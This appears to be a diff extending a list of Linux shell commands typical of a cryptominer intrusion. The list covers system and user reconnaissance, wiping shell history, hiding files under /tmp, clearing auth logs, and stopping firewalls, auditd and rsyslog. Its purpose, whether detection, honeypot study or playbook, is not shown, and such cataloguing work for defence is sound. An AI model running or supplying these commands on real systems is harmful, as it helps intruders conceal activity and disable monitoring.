@@ -30,12 +30,15 @@ getent passwd | awk -F: '$3 >= 1000 {print $1}'
 compgen -u
 cat /etc/os-release | grep PRETTY_NAME
 ps aux | grep -v grep | grep -i xmrig
+ps aux --sort=-%cpu | head -5
+cat /proc/1/cgroup
 which gcc wget curl python3 perl
 screen -ls
 tmux ls
 crontab -l 2>/dev/null | grep -v '^#'
 lsattr /etc/passwd
 lsattr ~/.ssh/authorized_keys
+ssh-keygen -l -f ~/.ssh/authorized_keys
 alias
 umask
 hash
@@ -103,7 +106,9 @@ unset HISTFILE
 export HISTFILE=/dev/null
 HISTSIZE=0
 rm -f ~/.bash_history
+ln -sf /dev/null ~/.bash_history
 shred -u ~/.bash_history
+mkdir /tmp/.ICE-unix/.x
 mv /tmp/kworker /tmp/.x
 touch -r /bin/ls /tmp/kworker
 cat /dev/null > /var/log/auth.log
@@ -118,6 +123,8 @@ ufw disable
 iptables -F
 service apparmor stop
 pkill -f auditd
+killall -9 rsyslogd
+echo 0 > /proc/sys/kernel/nmi_watchdog
 systemctl stop cron
 
 # --- command and control ---
